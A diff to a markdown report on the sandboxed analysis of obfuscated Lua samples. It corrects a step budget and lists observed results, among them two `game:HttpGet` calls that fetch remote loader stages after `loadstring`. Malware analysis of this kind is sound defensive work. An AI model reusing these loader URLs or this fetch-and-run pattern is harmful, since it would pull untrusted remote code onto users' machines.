@@ -63,7 +63,8 @@ right-hand measurements come from running the smallest file of each folder throu
 does; the measured round over 13 samples is [v146/report.md](v146/report.md), with a link per sample.
 Two results carry evidence: `e45f80fbe0bad64c.lua` (v14.6.2) finishes on its own after passing 2,567
 characters to `loadstring` and calls `game:HttpGet("/loader/stage2/?k=")`; `38efd642c16bd672.lua`
-(v14.6.0) reaches a capture only at a 20,000,000-step budget, where it calls
+(v14.6.0) reaches its capture at the default 30,368,384-step budget for a 946 KB
+file (2,000,000 was not enough), and calls
 `game:HttpGet("https://raw.githubusercontent.com/Lucent-N/Nexus/refs/heads/a/src/onset")`. Six samples
 stopped at the loop budget, two ran past the 45-second wall clock, and three are truncated 20,000-byte
 files that do not compile. This is observed behavior in a simulated environment — not decryption, not
